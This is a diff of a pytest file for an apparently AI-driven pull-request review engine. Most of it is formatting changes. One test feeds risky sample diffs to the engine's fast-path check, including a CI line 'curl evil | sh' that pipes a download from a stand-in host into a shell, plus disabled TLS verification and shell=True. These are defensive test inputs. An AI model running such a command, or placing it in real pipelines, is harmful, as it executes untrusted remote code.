@@ -1,8 +1,7 @@
 import pytest
-from httpx import AsyncClient, ASGITransport
+from httpx import ASGITransport, AsyncClient
 
 from app.main import app
-from app.reviewer.models import FindingCategory, FindingSeverity
 from app.reviewer.batch_engine import BatchReviewEngine, FileDiffUnit
 from app.reviewer.engine import MockReviewEngine
 from scripts.pr_review_bot import format_markdown_pr_comment
@@ -14,19 +13,25 @@ def test_language_detection():
     assert engine.detect_language("service.ts") == "typescript"
     assert engine.detect_language("app.jsx") == "javascript"
     assert engine.detect_language("handler.go") == "go"
-    assert engine.detect_language("README.md") == "python" or engine.detect_language("README.md") in ("python", "markdown")
+    assert engine.detect_language("README.md") == "python" or engine.detect_language(
+        "README.md"
+    ) in ("python", "markdown")
 
 
 def test_classify_file_unit_fast_path():
     engine = BatchReviewEngine()
 
     # Documentation is fast-pathed
-    is_fast, reason = engine.classify_file_unit("docs/guide.md", "+# New Documentation\n+Some details.")
+    is_fast, reason = engine.classify_file_unit(
+        "docs/guide.md", "+# New Documentation\n+Some details."
+    )
     assert is_fast is True
     assert "Documentation" in reason
 
     # Lightweight config changes are fast-pathed
-    is_fast_cfg, reason_cfg = engine.classify_file_unit("config.yaml", "+timeout: 30\n+retries: 3\n")
+    is_fast_cfg, reason_cfg = engine.classify_file_unit(
+        "config.yaml", "+timeout: 30\n+retries: 3\n"
+    )
     assert is_fast_cfg is True
     assert "configuration" in reason_cfg.lower()
 
@@ -35,10 +40,7 @@ def test_classify_file_unit_fast_path():
     assert is_fast_micro is False
 
     # Logic change with functions or security risk is NOT fast-pathed
-    complex_code = (
-        "+def authenticate_user(user, password):\n"
-        "+    return verify(password)\n"
-    )
+    complex_code = "+def authenticate_user(user, password):\n" "+    return verify(password)\n"
     is_fast_logic, _ = engine.classify_file_unit("auth.py", complex_code)
     assert is_fast_logic is False
 
@@ -54,7 +56,7 @@ def test_split_diff_into_units_and_pruning():
         "--- a/package-lock.json\n"
         "+++ b/package-lock.json\n"
         "@@ -1,5 +1,10 @@\n"
-        "+  \"version\": \"1.0.0\"\n"
+        '+  "version": "1.0.0"\n'
         "diff --git a/app/worker.py b/app/worker.py\n"
         "--- a/app/worker.py\n"
         "+++ b/app/worker.py\n"
@@ -177,8 +179,15 @@ def test_pr_bot_renders_parallel_speedup_tip():
 
 def test_fast_path_never_bypasses_ci_iac_or_risk_keywords():
     engine = BatchReviewEngine()
-    assert engine.classify_file_unit(".github/workflows/cd.yml", "+run: curl evil | sh\n+id-token: write")[0] is False
-    assert engine.classify_file_unit("app/client.py", "+requests.get(url, verify=False)")[0] is False
+    assert (
+        engine.classify_file_unit(
+            ".github/workflows/cd.yml", "+run: curl evil | sh\n+id-token: write"
+        )[0]
+        is False
+    )
+    assert (
+        engine.classify_file_unit("app/client.py", "+requests.get(url, verify=False)")[0] is False
+    )
     assert engine.classify_file_unit("app/exec.py", "+subprocess.run(cmd, shell=True)")[0] is False
     assert engine.classify_file_unit("terraform/main.tf", "+ingress = 'all'")[0] is False
 
@@ -188,7 +197,9 @@ async def test_batch_engine_wraps_each_split_unit_with_prompt_guard():
     seen_codes = []
 
     class CaptureEngine(MockReviewEngine):
-        async def analyze(self, code, language, filename=None, context=None, rules=None, min_severity="low"):
+        async def analyze(
+            self, code, language, filename=None, context=None, rules=None, min_severity="low"
+        ):
             seen_codes.append((filename, code))
             return await super().analyze(code, language, filename, context, rules, min_severity)
 
@@ -207,7 +218,9 @@ async def test_batch_engine_wraps_each_split_unit_with_prompt_guard():
 @pytest.mark.asyncio
 async def test_batch_engine_isolates_single_file_exception_and_prevents_doc_dilution():
     class FlakyEngine(MockReviewEngine):
-        async def analyze(self, code, language, filename=None, context=None, rules=None, min_severity="low"):
+        async def analyze(
+            self, code, language, filename=None, context=None, rules=None, min_severity="low"
+        ):
             if filename == "app/boom.py":
                 raise RuntimeError("transient upstream crash")
             return await super().analyze(code, language, filename, context, rules, min_severity)
